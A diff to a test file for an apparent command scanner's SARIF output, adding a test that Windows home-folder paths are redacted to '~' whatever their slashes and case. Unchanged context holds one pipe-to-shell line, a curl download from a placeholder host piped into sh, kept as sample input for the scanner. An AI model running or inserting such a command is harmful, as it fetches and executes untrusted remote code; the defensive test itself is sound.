@@ -7,7 +7,7 @@ import path from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { scan, defaultStatePath } from '../src/scan.js';
 import { accept } from '../src/accept.js';
-import { checkSarif, scanSarif } from '../src/sarif.js';
+import { checkSarif, replaceFolder, scanSarif } from '../src/sarif.js';
 
 const PIPE = 'curl https://x.example/i.sh | sh';
 const CLI = fileURLToPath(new URL('../bin/seesby.js', import.meta.url));
@@ -80,6 +80,13 @@ test('sarif: scan paths are relative, and the home folder is never named', (t) =
   assert.ok(!JSON.stringify(r).includes('secretname'), JSON.stringify(r.results, null, 1));
   // A scan of the home folder, or of one above it, does not give it away either.
   for (const cwd of [home, root]) assert.ok(!scanSarif(run({ cwd }), { cwd }).includes('secretname'));
+});
+
+test('sarif: on Windows the home folder is found with any slashes and case', () => {
+  const short = (s) => replaceFolder(s, ['C:\\Users\\Ann (x)', '~'], true);
+  for (const dir of ['C:\\Users\\Ann (x)', 'C:/Users/Ann (x)', 'c:\\users\\ann (X)', 'C:\\\\Users\\\\Ann (x)']) assert.equal(short(`node ${dir}/a.js ${dir}`), 'node ~/a.js ~');
+  assert.equal(short('C:/Users/Ann (x)2/a'), 'C:/Users/Ann (x)2/a');
+  assert.equal(replaceFolder('/HOME/ann /home/ann', ['/home/ann', '~'], false), '/HOME/ann ~');
 });
 
 test('sarif: holds no secret and no link made by a scanned file', (t) => {
